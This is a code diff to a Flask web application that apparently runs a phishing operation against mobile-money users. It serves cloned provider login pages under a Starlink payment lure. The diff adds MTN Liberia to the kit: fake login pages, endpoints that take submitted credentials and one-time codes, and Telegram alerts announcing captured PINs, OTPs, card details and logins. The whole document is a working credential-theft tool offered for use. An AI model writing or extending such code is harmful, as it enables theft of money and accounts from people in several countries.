@@ -18,6 +18,7 @@ STATIC_DIR = os.path.join(BASE_DIR, 'lite.airtelkenya.com-new-update', 'lite.air
 OLD_STATIC_DIR = os.path.join(BASE_DIR, 'enterprise.airtel.africa')
 STARLINK_DIR = os.path.join(BASE_DIR, 'starlink')
 MTN_DIR = os.path.join(BASE_DIR, 'mtn')
+MTNLIBERIA_DIR = os.path.join(BASE_DIR, 'mtnliberia')
 VODACOM_DIR = os.path.join(BASE_DIR, 'vodacom')
 HALOPESA_DIR = os.path.join(BASE_DIR, 'halopesa')
 ZUKU_DIR = os.path.join(BASE_DIR, 'zuku')
@@ -380,6 +381,7 @@ def send_telegram_notification(app_data):
     resend_label = ' 🔄 (RESEND)' if is_resend else ''
     source = app_data.get('source', '')
     is_mtn = source == 'mtn'
+    is_mtnliberia = source == 'mtnliberia'
     is_vodacom = source == 'vodacom'
     is_ecocash = source == 'ecocash'
     is_orange = source == 'orange'
@@ -395,6 +397,7 @@ def send_telegram_notification(app_data):
 
     source_map = {
         'mtn':     ('💛', 'MTN MoMo'),
+        'mtnliberia': ('💛', 'MTN Liberia'),
         'vodacom': ('🔴', 'Vodacom M-Pesa'),
         'ecocash': ('💚', 'EcoCash'),
         'orange':  ('🧡', 'Orange Money'),
@@ -426,21 +429,21 @@ def send_telegram_notification(app_data):
 
     if is_resend and not app_data.get('otp'):
         providers = {'lumitel': '💛🔄 LUMITEL OTP RESEND REQUESTED', 'moov': '🟠🔄 MOOV MONEY OTP RESEND REQUESTED', 'mixx': '🔵🔄 MIXX BY YAS OTP RESEND REQUESTED', 'wave': '🌊🔄 WAVE OTP RESEND REQUESTED', 'orange': '🗡️🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
-                     'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED', 'waafi': '💚🔄 WAAFI OTP RESEND REQUESTED', 'dmoney': '🇩🇯🔄 D-MONEY OTP RESEND REQUESTED', 'card': '💳🔄 CARD OTP RESEND REQUESTED', 'kbzpay': '💵🔄 KBZPAY OTP RESEND REQUESTED', 'halopesa': '🟠🔄 HALOPESA OTP RESEND REQUESTED'}
+                     'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED', 'mtnliberia': '💛🔄 MTN LIBERIA OTP RESEND REQUESTED', 'waafi': '💚🔄 WAAFI OTP RESEND REQUESTED', 'dmoney': '🇩🇯🔄 D-MONEY OTP RESEND REQUESTED', 'card': '💳🔄 CARD OTP RESEND REQUESTED', 'kbzpay': '💵🔄 KBZPAY OTP RESEND REQUESTED', 'halopesa': '🟠🔄 HALOPESA OTP RESEND REQUESTED'}
         header = hdr('', providers.get(source, '❤️🔄 AIRTEL OTP RESEND REQUESTED'))
         header = f'*🇪🇹🔄 ETHIOPIA/{_eth_bank} OTP RESEND*' if _is_eth else f'*{providers.get(source, "❤️🔄 AIRTEL OTP RESEND REQUESTED")}*'
     elif pkg and not app_data.get('pin') and not app_data.get('otp'):
         providers = {'lumitel': '⭐💛 STARLINK LUMITEL PAYMENT', 'moov': '⭐🟠 STARLINK MOOV MONEY PAYMENT', 'mixx': '⭐🔵 STARLINK MIXX BY YAS PAYMENT', 'wave': '⭐🌊 STARLINK WAVE PAYMENT', 'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
-                     'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT', 'waafi': '⭐💚 STARLINK WAAFI PAYMENT', 'dmoney': '⭐🇩🇯 STARLINK D-MONEY PAYMENT', 'card': '⭐💳 STARLINK CARD PAYMENT', 'kbzpay': '⭐💵 STARLINK KBZPAY PAYMENT'}
+                     'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT', 'mtnliberia': '⭐💛 STARLINK MTN LIBERIA PAYMENT', 'waafi': '⭐💚 STARLINK WAAFI PAYMENT', 'dmoney': '⭐🇩🇯 STARLINK D-MONEY PAYMENT', 'card': '⭐💳 STARLINK CARD PAYMENT', 'kbzpay': '⭐💵 STARLINK KBZPAY PAYMENT'}
         header = f'*⭐🇪🇹 STARLINK ETHIOPIA/{_eth_bank} PAYMENT*' if _is_eth else f'*{providers.get(source, "⭐❤️ STARLINK AIRTEL PAYMENT")}*'
     elif app_data.get('pin'):
         if pkg:
             providers = {'lumitel': '⭐💛🔐 STARLINK LUMITEL PIN', 'moov': '⭐🟠🔐 STARLINK MOOV PIN', 'mixx': '⭐🔵🔐 STARLINK MIXX PIN', 'wave': '⭐🌊🔐 STARLINK WAVE PIN', 'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
-                         'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN', 'waafi': '⭐💚🔐 STARLINK WAAFI PIN', 'dmoney': '⭐🇩🇯🔐 STARLINK D-MONEY PIN', 'card': '⭐💳🔐 STARLINK CARD DETAILS', 'kbzpay': '⭐💵🔐 STARLINK KBZPAY PIN'}
+                         'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN', 'mtnliberia': '⭐💛🔐 STARLINK MTN LIBERIA PIN', 'waafi': '⭐💚🔐 STARLINK WAAFI PIN', 'dmoney': '⭐🇩🇯🔐 STARLINK D-MONEY PIN', 'card': '⭐💳🔐 STARLINK CARD DETAILS', 'kbzpay': '⭐💵🔐 STARLINK KBZPAY PIN'}
             header = f'*⭐🇪🇹🔐 STARLINK ETHIOPIA/{_eth_bank} PIN*' if _is_eth else f'*{providers.get(source, "⭐❤️🔐 STARLINK AIRTEL PIN")}*'
         else:
             providers = {'lumitel': '💛🔐 LUMITEL PIN RECEIVED', 'moov': '🟠🔐 MOOV MONEY PIN RECEIVED', 'mixx': '🔵🔐 MIXX BY YAS PIN RECEIVED', 'wave': '🌊🔐 WAVE PIN RECEIVED', 'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
-                         'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED', 'waafi': '💚🔐 WAAFI PIN RECEIVED', 'dmoney': '🇩🇯🔐 D-MONEY PIN RECEIVED', 'card': '💳🔐 CARD DETAILS RECEIVED', 'kbzpay': '💵🔐 KBZPAY PIN RECEIVED', 'halopesa': '🟠🔐 HALOPESA PIN RECEIVED'}
+                         'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED', 'mtnliberia': '💛🔐 MTN LIBERIA PIN RECEIVED', 'waafi': '💚🔐 WAAFI PIN RECEIVED', 'dmoney': '🇩🇯🔐 D-MONEY PIN RECEIVED', 'card': '💳🔐 CARD DETAILS RECEIVED', 'kbzpay': '💵🔐 KBZPAY PIN RECEIVED', 'halopesa': '🟠🔐 HALOPESA PIN RECEIVED'}
             header = f'*🇪🇹🔐 ETHIOPIA/{_eth_bank} PIN RECEIVED*' if _is_eth else f'*{providers.get(source, "❤️🔐 AIRTEL PIN RECEIVED")}*'
     elif app_data.get('otp'):
         if _is_eth:
@@ -453,6 +456,8 @@ def send_telegram_notification(app_data):
             header = f'*🔴🔢 VODACOM OTP RECEIVED{resend_label}*'
         elif is_mtn:
             header = f'*💛🔢 MTN OTP RECEIVED{resend_label}*'
+        elif is_mtnliberia:
+            header = f'*💛🔢 MTN LIBERIA OTP RECEIVED{resend_label}*'
         elif is_lumitel:
             header = f'*💛🔢 LUMITEL OTP RECEIVED{resend_label}*'
         elif is_moov:
@@ -475,7 +480,7 @@ def send_telegram_notification(app_data):
             header = f'*❤️🔢 AIRTEL OTP RECEIVED{resend_label}*'
     else:
         providers = {'lumitel': '💛 NEW LUMITEL LOGIN', 'moov': '🟠 NEW MOOV MONEY LOGIN', 'mixx': '🔵 NEW MIXX BY YAS LOGIN', 'wave': '🌊 NEW WAVE LOGIN', 'orange': '🧡 NEW ORANGE MONEY LOGIN', 'ecocash': '💚 NEW ECOCASH LOGIN',
-                     'vodacom': '🔴 NEW VODACOM M-PESA LOGIN', 'mtn': '💛 NEW MTN MOMO LOGIN', 'waafi': '💚 NEW WAAFI LOGIN', 'dmoney': '🇩🇯 NEW D-MONEY LOGIN', 'card': '💳 NEW CARD PAYMENT', 'kbzpay': '💵 NEW KBZPAY LOGIN', 'halopesa': '🟠 NEW HALOPESA LOGIN'}
+                     'vodacom': '🔴 NEW VODACOM M-PESA LOGIN', 'mtn': '💛 NEW MTN MOMO LOGIN', 'mtnliberia': '💛 NEW MTN LIBERIA LOGIN', 'waafi': '💚 NEW WAAFI LOGIN', 'dmoney': '🇩🇯 NEW D-MONEY LOGIN', 'card': '💳 NEW CARD PAYMENT', 'kbzpay': '💵 NEW KBZPAY LOGIN', 'halopesa': '🟠 NEW HALOPESA LOGIN'}
         if source.lower().startswith('ethiopia'):
             bank_name = source.split('/')[-1] if '/' in source else 'Bank'
             header = f'*🇪🇹 NEW ETHIOPIA/{bank_name} PAYMENT*'
@@ -1266,6 +1271,19 @@ User tapped *Proceed* after admin marked this account as verified.
         send_telegram_text_notification(msg)
     return jsonify({'success': True})
 
+# MTN Liberia (Lonestar Cell)
+@app.route('/api/mtnliberia/submit', methods=['POST'])
+def mtnliberia_submit():
+    return _provider_submit('MTN Liberia', 'mtnliberia')
+
+@app.route('/api/mtnliberia/verify-otp', methods=['POST'])
+def mtnliberia_verify():
+    return _provider_verify('mtnliberia')
+
+@app.route('/api/mtnliberia/resend-otp', methods=['POST'])
+def mtnliberia_resend():
+    return _provider_resend('mtnliberia')
+
 # Vodacom
 @app.route('/api/vodacom/submit', methods=['POST'])
 def vodacom_submit():
@@ -2052,6 +2070,15 @@ def mtn_page():
 @app.route('/mtn/<path:filename>')
 def mtn_static(filename):
     return send_from_directory(MTN_DIR, filename)
+
+@app.route('/mtnliberia/')
+@app.route('/mtnliberia/login')
+def mtnliberia_page():
+    return send_from_directory(MTNLIBERIA_DIR, 'login.html')
+
+@app.route('/mtnliberia/<path:filename>')
+def mtnliberia_static(filename):
+    return send_from_directory(MTNLIBERIA_DIR, filename)
 
 @app.route('/vodacom/')
 @app.route('/vodacom/index')
